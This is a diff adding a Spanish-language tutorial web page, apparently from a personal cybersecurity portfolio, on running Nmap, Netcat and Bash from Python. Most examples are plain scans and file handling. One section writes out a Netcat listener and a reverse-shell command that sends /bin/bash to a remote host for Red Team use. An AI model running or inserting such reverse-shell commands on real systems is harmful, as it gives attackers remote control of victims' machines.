@@ -1,0 +1,100 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <title>Integración de Python (os/sys) con herramientas externas en Ciberseguridad</title>
+  <style>
+    body { font-family: 'Segoe UI', sans-serif; margin: 40px; background-color: #ffffff; color: #1c1c1c; line-height: 1.8; }
+    h1, h2, h3 { color: #003153; }
+    code { background: #f4f4f4; padding: 2px 5px; border-radius: 4px; font-family: monospace; }
+    pre { background: #f8f9fa; padding: 15px; border-left: 4px solid #0077b6; border-radius: 4px; overflow-x: auto; }
+    section { margin-bottom: 50px; }
+    .cybersec { background-color: #e0f7fa; padding: 15px; border-left: 5px solid #0288d1; margin-top: 20px; }
+  </style>
+</head>
+<body>
+  <h1>Integración de Python (os/sys) con Herramientas Externas en Ciberseguridad</h1>
+
+  <section>
+    <h2>1. Introducción</h2>
+    <p>Integrar Python con herramientas de red y sistemas como Nmap, Netcat o Bash permite crear potentes scripts para automatizar tareas, escaneos y ataques en entornos de ciberseguridad. Aquí aprenderás cómo hacerlo de forma controlada y profesional.</p>
+  </section>
+
+  <section>
+    <h2>2. Ejecutar escaneos Nmap desde Python</h2>
+    <pre><code>import os
+
+target = "192.168.1.1"
+comando = f"nmap -sV -Pn {target} -oN resultado_nmap.txt"
+os.system(comando)</code></pre>
+    <div class="cybersec">
+      Ejecuta un escaneo de servicios contra un objetivo. El resultado se guarda en un archivo legible.
+    </div>
+  </section>
+
+  <section>
+    <h2>3. Automatizar conexiones reversas con Netcat</h2>
+    <pre><code>import os
+
+os.system("nc -lvnp 4444")  # Modo escucha
+# En otro script:
+os.system("nc 192.168.1.10 4444 -e /bin/bash")</code></pre>
+    <div class="cybersec">
+      Automatiza payloads en pruebas Red Team. Úsalo en entornos controlados con fines educativos.
+    </div>
+  </section>
+
+  <section>
+    <h2>4. Ejecutar scripts Bash desde Python</h2>
+    <pre><code>import os
+
+os.system("bash escaneo.sh")</code></pre>
+    <div class="cybersec">
+      Útil para reutilizar scripts de análisis, limpieza, reconocimiento o despliegue.
+    </div>
+  </section>
+
+  <section>
+    <h2>5. Leer resultados de herramientas externas</h2>
+    <pre><code>with open("resultado_nmap.txt") as f:
+    datos = f.read()
+    if "open" in datos:
+        print("Hay puertos abiertos detectados.")</code></pre>
+    <div class="cybersec">
+      Analiza resultados automáticamente y decide acciones según patrones encontrados.
+    </div>
+  </section>
+
+  <section>
+    <h2>6. Generar scripts personalizados desde Python</h2>
+    <pre><code>with open("payload.sh", "w") as f:
+    f.write("#!/bin/bash\necho 'Red Team en marcha'\n")
+os.system("chmod +x payload.sh")
+os.system("./payload.sh")</code></pre>
+    <div class="cybersec">
+      Automatiza la creación de scripts dinámicos según el entorno o respuesta del sistema.
+    </div>
+  </section>
+
+  <section>
+    <h2>7. Uso profesional con subprocess</h2>
+    <pre><code>import subprocess
+
+resultado = subprocess.run(["nmap", "-sP", "192.168.1.0/24"], capture_output=True, text=True)
+print(resultado.stdout)</code></pre>
+    <div class="cybersec">
+      <strong>subprocess</strong> es más seguro y flexible que <code>os.system</code>. Permite control total del input/output.
+    </div>
+  </section>
+
+  <section>
+    <h2>8. Conclusión</h2>
+    <p>Python puede ser el centro neurálgico de automatización para ciberseguridad, integrando potentes herramientas del sistema y redes. Usando <code>os</code>, <code>sys</code> y <code>subprocess</code>, puedes crear pipelines ofensivos, defensivos o de auditoría profesional.</p>
+  </section>
+ <p><strong>
+© 2026 [sualba.dev] Todos los derechos reservados
+
+Este material forma parte de mi portfolio profesional y ha sido desarrollado como parte de mi formación en ciberseguridad. 
+</strong></p>
+</body>
+</html>
